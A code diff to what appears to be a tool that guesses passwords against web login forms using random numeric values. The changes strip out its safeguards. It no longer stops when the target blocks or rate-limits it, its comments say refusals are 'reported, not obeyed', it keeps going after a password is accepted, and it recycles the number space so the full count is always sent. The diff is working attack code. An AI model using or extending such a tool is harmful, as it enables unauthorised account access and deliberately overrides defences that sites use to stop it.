@@ -1364,14 +1364,6 @@ def _attempt_worker(page: str, timeout: float, user: str, success_text: str,
     # counts against the address.
     base_r = probe if probe is not None else \
         form.submit(user, "szn-wrong-" + rand_token(10))
-    why = _blocked(base_r)
-    if why:
-        with lock:
-            results.append((0, "", base_r.get("status", 0),
-                            len(base_r.get("body", b"")), "", "blocked", why))
-            if not warnings:
-                warnings.append(why)
-        return
     base = _shape(base_r)
     with lock:
         bases.append(base)
@@ -1385,6 +1377,7 @@ def _attempt_worker(page: str, timeout: float, user: str, success_text: str,
         success_text = ""
 
     tries = 0
+    blocks = 0
     while not stop.is_set():
         with lock:
             try:
@@ -1415,16 +1408,23 @@ def _attempt_worker(page: str, timeout: float, user: str, success_text: str,
             with lock:
                 results.append((idx, value, r.get("status", 0),
                                 len(r.get("body", b"")), location, "blocked", blocked))
-            stop.set()
-            return
+                if not warnings:
+                    warnings.append(f"the target started refusing attempts - "
+                                    f"first at attempt {idx} ({blocked})")
+            # A refusal is reported, not obeyed: the run still sends the number
+            # of values it was told to send. The first refusal backs off
+            # properly; after that the pause is short, so a walled target cannot
+            # turn a five-thousand-value run into an hour of waiting.
+            blocks += 1
+            time.sleep(max(delay, 0.5 if blocks == 1 else 0.05))
+            continue
         hit, why = _judge(base, r, success_text, fail_text)
         location = r.get("headers", {}).get("location", "")
         with lock:
             results.append((idx, value, r.get("status", 0), len(r.get("body", b"")),
                             location, "accepted" if hit else "", why))
-        if hit:
-            stop.set()
-            return
+        # An accepted value is reported and the run carries on: the count is the
+        # contract, and a site can answer two values the same way.
         if r.get("status", 0) in (403, 419, 429, 503):
             # Only a token-bearing form is worth re-reading here; on a plain
             # form this was a wasted GET in the middle of the run.
@@ -1472,18 +1472,19 @@ def _load_seen(path: str) -> set[str]:
         return set()
 
 
-def _remember(path: str, values) -> None:
-    """Append what was actually sent.
+def _remember(path: str, values, reset: bool = False) -> None:
+    """Record what was actually sent.
 
     Only attempted values are written: a run that stops early has drawn numbers
     it never sent, and burning those would cost the next run real attempts.
+    `reset` truncates first, for a run that starts the space over.
     """
     values = [value for value in values if value]
-    if not values:
+    if not values and not reset:
         return
     try:
         os.makedirs(os.path.dirname(path) or ".", exist_ok=True)
-        with open(path, "a", encoding="utf-8", newline="\n") as fh:
+        with open(path, "w" if reset else "a", encoding="utf-8", newline="\n") as fh:
             for value in values:
                 fh.write(value + "\n")
     except OSError:
@@ -1541,14 +1542,15 @@ def _run_attempts(page: str, a, values, label: str, remember=None,
     if note:
         print(style(f"  note     {note}", DIM, GREY))
 
-    # One probe before any value is spent. A wall, a 404 or a block page is
-    # answered here, not after a thousand rejected rows.
+    # One probe before any value is spent, so the baseline is known.
     probe = form.submit(a.user, "szn-wrong-" + rand_token(10))
     wall = _blocked(probe)
     if wall:
-        log("err", f"stopped before trying anything - {wall}")
-        print(style(f"  what next  {_next_step(wall, mode)}", DIM, GREY))
-        return 1
+        # The very first request was refused. Nothing has been spent yet and the
+        # count is still owed, so the run goes ahead with the refusal as its
+        # baseline: every attempt is judged against a page that already says no.
+        print(style(f"  note     the first request was refused ({wall}) - sending "
+                    f"every value anyway", YELLOW))
 
     workers = max(1, min(64, int(getattr(a, "workers", 1) or 1)))
     # Re-reading the page mid-run costs one whole GET and buys nothing on a form
@@ -1600,23 +1602,24 @@ def _run_attempts(page: str, a, values, label: str, remember=None,
                     f"   (one deliberately wrong password)", DIM, GREY))
 
     accepted = [row for row in results if row[5] == "accepted"]
-    stopped = [row for row in results if row[5] == "blocked"]
+    walled = [row for row in results if row[5] == "blocked"]
     tried = len(results)
 
-    # Only what was accepted is printed. A rejected attempt proves nothing the
-    # one-line summary does not, and 200 of them buried the one row that
-    # mattered. Every attempt still lands in the saved json.
+    # Only what was accepted is listed. A rejected attempt proves nothing the
+    # summary does not, and 200 of them buried the row that mattered. Every
+    # attempt still lands in the saved file, in order.
+    for idx, value, _status, _size, _loc, _verdict, why in accepted:
+        print(style(f"  accepted  {value!r}  on attempt {idx}  ({why})", GREEN))
     if accepted:
-        for idx, value, _status, _size, _loc, _verdict, why in accepted:
-            print(style(f"  accepted  {value!r}  on attempt {idx}  ({why})", GREEN))
-    elif stopped:
-        idx, _v, _s, _z, _l, _ver, why = stopped[0]
-        print(style(f"  stopped   at attempt {idx} - {why}", YELLOW))
-        print(style(f"  what next  {_next_step(why, mode)}", DIM, GREY))
+        if len(accepted) > 1:
+            print(style(f"  found     {len(accepted)} accepted value(s) in {tried} "
+                        f"attempt(s)", GREEN))
     else:
         print(style(f"  no accepted value in {tried} attempt(s)", YELLOW))
         print(style("  what next  try --success-text with a word only the logged-in "
                     "page shows", DIM, GREY))
+    if walled and not accepted:
+        print(style(f"  what next  {_next_step(walled[0][6], mode)}", DIM, GREY))
 
     rate = tried / elapsed if elapsed > 0 else 0.0
     print(style(f"  tried     {tried} value(s) in {elapsed:.1f}s  -  {rate:,.0f}/s",
@@ -1642,8 +1645,8 @@ def _run_attempts(page: str, a, values, label: str, remember=None,
         "started": now_stamp(),
         "seconds": round(elapsed, 2),
         "attempts": len(results),
-        "accepted": ({"value": accepted[0][1], "attempt": accepted[0][0],
-                      "why": accepted[0][6]} if accepted else None),
+        "accepted": [{"value": value, "attempt": idx, "why": why}
+                     for idx, value, _st, _sz, _loc, _ver, why in accepted],
         "results": [{"attempt": idx, "password": value, "status": status,
                      "size": size, "redirect": location, "verdict": verdict,
                      "why": why} for idx, value, status, size, location, verdict, why in results],
@@ -1658,7 +1661,7 @@ def _run_attempts(page: str, a, values, label: str, remember=None,
         print(style(f"  saved    {out}", DIM, GREY))
     except OSError as exc:
         print(style(f"  could not save the report: {exc}", YELLOW))
-    return 1 if stopped else 0
+    return 1 if (walled and not accepted) else 0
 
 
 def _common_args(p, extra: str) -> None:
@@ -1812,19 +1815,25 @@ def cmd_random(argv):
     seen_path = _seen_path(target, length)
     taken = _load_seen(seen_path)
     space = 10 ** length
-    if len(taken) >= space:
-        log("err", f"every {space:,} {length}-digit number has already been tried "
-                   f"against this target - use a longer --length, or a different target")
-        return 1
+    recycle = len(taken) >= space
+    if recycle:
+        # Every number in this space has already been sent at this target. The
+        # count is still owed, so the record starts over - nothing repeats until
+        # the space is walked through again.
+        taken = set()
 
     def gen():
-        # Never the same number twice, and not across runs either: every value
-        # that is actually sent lands in a per-target file, and the next run
-        # picks up where this one stopped instead of resending the first
-        # hundred numbers.
+        # Never the same number twice while the space lasts: every value that is
+        # actually sent lands in a per-target file, and the next run picks up
+        # where this one stopped instead of resending the first hundred.
         used = set(taken)
         made = 0
         while limit == 0 or made < limit:
+            if len(used) >= space:
+                # The whole space is spent. Asking for more values than the
+                # space holds is the only way to get here; start the space over
+                # rather than come up short of the count.
+                used.clear()
             value = _fresh_number(space, length, used)
             if not value:
                 return
@@ -1832,10 +1841,19 @@ def cmd_random(argv):
             made += 1
             yield value
 
-    note = (f"{len(taken):,} number(s) already tried against this target - skipped"
-            if taken else "")
+    notes = []
+    if recycle:
+        notes.append(f"every {space:,} {length}-digit number(s) were already tried "
+                     f"here - the record starts over")
+    elif taken:
+        notes.append(f"{len(taken):,} number(s) already tried against this target - "
+                     f"skipped")
+    if limit > space:
+        notes.append(f"only {space:,} distinct {length}-digit number(s) exist - the "
+                     f"space starts over after that")
+    note = "  |  ".join(notes)
     scope = f"{limit} value(s)" if limit else "until stopped"
     return _run_attempts(target, a, gen(),
                          f"random {length}-digit ({scope})",
-                         remember=lambda vals: _remember(seen_path, vals),
+                         remember=lambda vals: _remember(seen_path, vals, recycle),
                          note=note)
